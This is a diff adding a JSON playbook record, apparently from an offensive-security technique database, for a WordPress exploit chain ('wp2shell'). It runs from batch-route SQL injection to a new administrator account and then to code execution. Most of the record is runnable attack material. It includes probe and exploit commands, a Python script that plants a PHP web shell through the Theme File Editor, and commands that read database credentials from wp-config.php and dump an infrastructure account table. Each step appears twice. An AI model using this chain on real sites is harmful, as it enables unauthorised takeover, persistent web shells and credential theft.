@@ -1,0 +1,349 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "wordpress-wp2shell-batch-sqli-admin-theme-rce",
+  "technique_id": "TECH-8CCE5470104AB219",
+  "name": "WordPress wp2shell — batch-route SQLi to admin and theme-editor RCE",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "wordpress",
+  "platform": "WordPress 6.9.0–6.9.4 / 7.0.0–7.0.1",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "WordPress",
+    "REST API",
+    "PHP",
+    "MySQL"
+  ],
+  "description": "CVE-2026-63030 (batch-route confusion) plus CVE-2026-60137 (author__not_in SQLi) lets an unauthenticated attacker create an administrator through nested REST batch requests. A public wp2shell client can check the batch marker pattern and run the SQLi-to-admin bridge. When plugin upload is blocked or times out, log in with the generated admin and use the Theme File Editor to write a PHP command shell into a theme pattern file, then trigger it over HTTP.",
+  "concept": "Turn a vulnerable WordPress REST batch endpoint into an authenticated admin session and then into PHP code execution as the web user.",
+  "objective": "Turn a vulnerable WordPress REST batch endpoint into an authenticated admin session and then into PHP code execution as the web user.",
+  "prerequisites": [],
+  "indicators": [
+    "WordPress 6.9.x before 6.9.5 or 7.0.x before 7.0.2",
+    "POST to /wp-json/batch/v1 or /?rest_route=/batch/v1 returns HTTP 207",
+    "Batch probe markers: parse_path_failed, block_cannot_read, rest_batch_not_allowed",
+    "Theme File Editor available in wp-admin and theme files are writable"
+  ],
+  "flag_method": {
+    "method": "Use the leaked infrastructure credentials or web shell to read the user flag, then continue the host chain.",
+    "location": "WordPress database custom table and host user home directories",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "The batch endpoint can be reached through both /wp-json/batch/v1 and ?rest_route=/batch/v1.",
+    "Plugin upload can hang or be blocked while the generated admin account remains valid.",
+    "The Theme File Editor is a reliable post-admin RCE path when plugin upload is unavailable.",
+    "Always enumerate non-standard WordPress tables; they commonly hold infrastructure credentials."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Icex0/wp2shell-poc",
+    "url": "https://github.com/Icex0/wp2shell-poc",
+    "author": "Icex0 and contributors",
+    "license": "see repository",
+    "retrieved_at": "2026-12-02",
+    "source_urls": [
+      "https://github.com/Icex0/wp2shell-poc"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Icex0/wp2shell-poc"
+  ],
+  "source_repository": "Icex0/wp2shell-poc",
+  "author": "Icex0 and contributors",
+  "license": "see repository",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Reproduced on a WordPress 6.9 target: wp2shell check returned the vulnerable marker pattern, the SQLi-to-admin bridge created an administrator, plugin upload timed out, and the Theme File Editor path produced command execution as www-data.",
+    "evidence": "Batch probe returned HTTP 207 with parse_path_failed/block_cannot_read/rest_batch_not_allowed; generated admin login succeeded; theme-editor update returned 'File edited successfully'; the theme pattern URL executed id as www-data.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T06:32:05.284348+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Reproduced on a WordPress 6.9 target: wp2shell check returned the vulnerable marker pattern, the SQLi-to-admin bridge created an administrator, plugin upload timed out, and the Theme File Editor path produced command execution as www-data. Batch probe returned HTTP 207 with parse_path_failed/block_cannot_read/rest_batch_not_allowed; generated admin login succeeded; theme-editor update returned 'File edited successfully'; the theme pattern URL executed id as www-data.",
+  "when": {
+    "signals": [
+      "WordPress version is 6.9.0–6.9.4 or 7.0.0–7.0.1",
+      "Batch endpoint is reachable anonymously",
+      "Goal is pre-auth admin creation or web-shell RCE"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "Linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "fingerprint-version-and-batch",
+      "order": 1,
+      "phase": "recon",
+      "title": "Fingerprint WordPress and the batch endpoint",
+      "action": "Confirm the WordPress version and probe the batch endpoint with the route-confusion marker sequence. A vulnerable build returns HTTP 207 with parse_path_failed, block_cannot_read, and rest_batch_not_allowed markers.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/wp-json/' | head -c 500; curl -sS -X POST 'http://TARGET/?rest_route=/batch/v1' -H 'Content-Type: application/json' --data '{\"requests\":[]}' -i | head -30",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/wp-json/' | head -c 500; curl -sS -X POST 'http://TARGET/?rest_route=/batch/v1' -H 'Content-Type: application/json' --data '{\"requests\":[]}' -i | head -30",
+          "description": "",
+          "expected": "WordPress 6.9.x/7.0.x and a 207 batch response with the marker pattern."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "WordPress 6.9.x/7.0.x and a 207 batch response with the marker pattern.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try both /wp-json/batch/v1 and ?rest_route=/batch/v1; permalink structure may hide /wp-json/.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "check-and-create-admin",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Run the wp2shell check and SQLi-to-admin bridge",
+      "action": "Use a reviewed wp2shell client to confirm the batch-route confusion, then run the shell command without credentials. It creates a generated administrator through the SQLi-to-customizer bridge and prints the username, email, and password.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 wp2shell.py check http://TARGET/; python3 wp2shell.py shell http://TARGET/ --cmd 'id'",
+      "commands": [
+        {
+          "shell": "python3 wp2shell.py check http://TARGET/; python3 wp2shell.py shell http://TARGET/ --cmd 'id'",
+          "description": "",
+          "expected": "VULNERABLE marker, then an administrator account and credentials."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "VULNERABLE marker, then an administrator account and credentials.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the plugin upload times out, keep the generated admin credentials; they are still valid for wp-admin.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "theme-editor-webshell",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Write a PHP command shell through the Theme File Editor",
+      "action": "Log in as the generated admin. Open Appearance → Theme File Editor, select a theme pattern file, and replace it with a minimal PHP command shell. Submit the update with the page nonce, then access the theme file over HTTP with a command parameter.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import requests, re\ns = requests.Session()\nT = 'http://TARGET'\ns.post(T + '/wp-login.php', data={'log': 'ADMIN_USER', 'pwd': 'ADMIN_PASS', 'wp-submit': 'Log In', 'redirect_to': T + '/wp-admin/', 'testcookie': '1'})\nr = s.get(T + '/wp-admin/theme-editor.php?file=patterns%2Fcontact-info-locations.php&theme=twentytwentyfive')\nnonce = re.search(r'name=\"nonce\" value=\"([^\"]+)\"', r.text).group(1)\npayload = \"<?php if(isset($_GET['c'])){echo 'X::'.shell_exec($_GET['c']).'::Y';} ?>\"\ns.post(T + '/wp-admin/theme-editor.php', data={'nonce': nonce, 'newcontent': payload, 'file': 'patterns/contact-info-locations.php', 'theme': 'twentytwentyfive', 'action': 'update', 'submit': 'Update File'})\nprint(s.get(T + '/wp-content/themes/twentytwentyfive/patterns/contact-info-locations.php', params={'c': 'id'}).text)",
+      "language": "python",
+      "tool": "",
+      "expected": "Command output from the web user (often www-data).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try another writable theme/plugin file, or use the plugin upload path if it is not blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "extract-app-secrets",
+      "order": 4,
+      "phase": "post_exploitation",
+      "title": "Read wp-config and application-only database tables",
+      "action": "Use the web shell to read wp-config.php for DB credentials, then query the WordPress database for non-standard tables. Custom infrastructure/account tables often leak lateral-movement credentials.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "grep -E 'DB_(NAME|USER|PASSWORD|HOST)' /var/www/html/wp-config.php; mysql -u DBUSER -p'DBPASS' DBNAME -e 'SHOW TABLES; SELECT * FROM wp_infra_accounts;'",
+      "commands": [
+        {
+          "shell": "grep -E 'DB_(NAME|USER|PASSWORD|HOST)' /var/www/html/wp-config.php; mysql -u DBUSER -p'DBPASS' DBNAME -e 'SHOW TABLES; SELECT * FROM wp_infra_accounts;'",
+          "description": "",
+          "expected": "Database credentials and any custom account table contents."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Database credentials and any custom account table contents.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a PHP mysqli snippet if the mysql client is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "fingerprint-version-and-batch",
+      "order": 1,
+      "phase": "recon",
+      "title": "Fingerprint WordPress and the batch endpoint",
+      "action": "Confirm the WordPress version and probe the batch endpoint with the route-confusion marker sequence. A vulnerable build returns HTTP 207 with parse_path_failed, block_cannot_read, and rest_batch_not_allowed markers.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/wp-json/' | head -c 500; curl -sS -X POST 'http://TARGET/?rest_route=/batch/v1' -H 'Content-Type: application/json' --data '{\"requests\":[]}' -i | head -30",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/wp-json/' | head -c 500; curl -sS -X POST 'http://TARGET/?rest_route=/batch/v1' -H 'Content-Type: application/json' --data '{\"requests\":[]}' -i | head -30",
+          "description": "",
+          "expected": "WordPress 6.9.x/7.0.x and a 207 batch response with the marker pattern."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "WordPress 6.9.x/7.0.x and a 207 batch response with the marker pattern.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try both /wp-json/batch/v1 and ?rest_route=/batch/v1; permalink structure may hide /wp-json/.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "check-and-create-admin",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Run the wp2shell check and SQLi-to-admin bridge",
+      "action": "Use a reviewed wp2shell client to confirm the batch-route confusion, then run the shell command without credentials. It creates a generated administrator through the SQLi-to-customizer bridge and prints the username, email, and password.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 wp2shell.py check http://TARGET/; python3 wp2shell.py shell http://TARGET/ --cmd 'id'",
+      "commands": [
+        {
+          "shell": "python3 wp2shell.py check http://TARGET/; python3 wp2shell.py shell http://TARGET/ --cmd 'id'",
+          "description": "",
+          "expected": "VULNERABLE marker, then an administrator account and credentials."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "VULNERABLE marker, then an administrator account and credentials.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the plugin upload times out, keep the generated admin credentials; they are still valid for wp-admin.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "theme-editor-webshell",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Write a PHP command shell through the Theme File Editor",
+      "action": "Log in as the generated admin. Open Appearance → Theme File Editor, select a theme pattern file, and replace it with a minimal PHP command shell. Submit the update with the page nonce, then access the theme file over HTTP with a command parameter.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import requests, re\ns = requests.Session()\nT = 'http://TARGET'\ns.post(T + '/wp-login.php', data={'log': 'ADMIN_USER', 'pwd': 'ADMIN_PASS', 'wp-submit': 'Log In', 'redirect_to': T + '/wp-admin/', 'testcookie': '1'})\nr = s.get(T + '/wp-admin/theme-editor.php?file=patterns%2Fcontact-info-locations.php&theme=twentytwentyfive')\nnonce = re.search(r'name=\"nonce\" value=\"([^\"]+)\"', r.text).group(1)\npayload = \"<?php if(isset($_GET['c'])){echo 'X::'.shell_exec($_GET['c']).'::Y';} ?>\"\ns.post(T + '/wp-admin/theme-editor.php', data={'nonce': nonce, 'newcontent': payload, 'file': 'patterns/contact-info-locations.php', 'theme': 'twentytwentyfive', 'action': 'update', 'submit': 'Update File'})\nprint(s.get(T + '/wp-content/themes/twentytwentyfive/patterns/contact-info-locations.php', params={'c': 'id'}).text)",
+      "language": "python",
+      "tool": "",
+      "expected": "Command output from the web user (often www-data).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try another writable theme/plugin file, or use the plugin upload path if it is not blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "extract-app-secrets",
+      "order": 4,
+      "phase": "post_exploitation",
+      "title": "Read wp-config and application-only database tables",
+      "action": "Use the web shell to read wp-config.php for DB credentials, then query the WordPress database for non-standard tables. Custom infrastructure/account tables often leak lateral-movement credentials.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "grep -E 'DB_(NAME|USER|PASSWORD|HOST)' /var/www/html/wp-config.php; mysql -u DBUSER -p'DBPASS' DBNAME -e 'SHOW TABLES; SELECT * FROM wp_infra_accounts;'",
+      "commands": [
+        {
+          "shell": "grep -E 'DB_(NAME|USER|PASSWORD|HOST)' /var/www/html/wp-config.php; mysql -u DBUSER -p'DBPASS' DBNAME -e 'SHOW TABLES; SELECT * FROM wp_infra_accounts;'",
+          "description": "",
+          "expected": "Database credentials and any custom account table contents."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Database credentials and any custom account table contents.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a PHP mysqli snippet if the mysql client is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "wp2shell",
+    "wpscan"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T06:32:05.284695+00:00",
+  "updated_at": "2026-12-02T06:32:05.312045+00:00"
+}
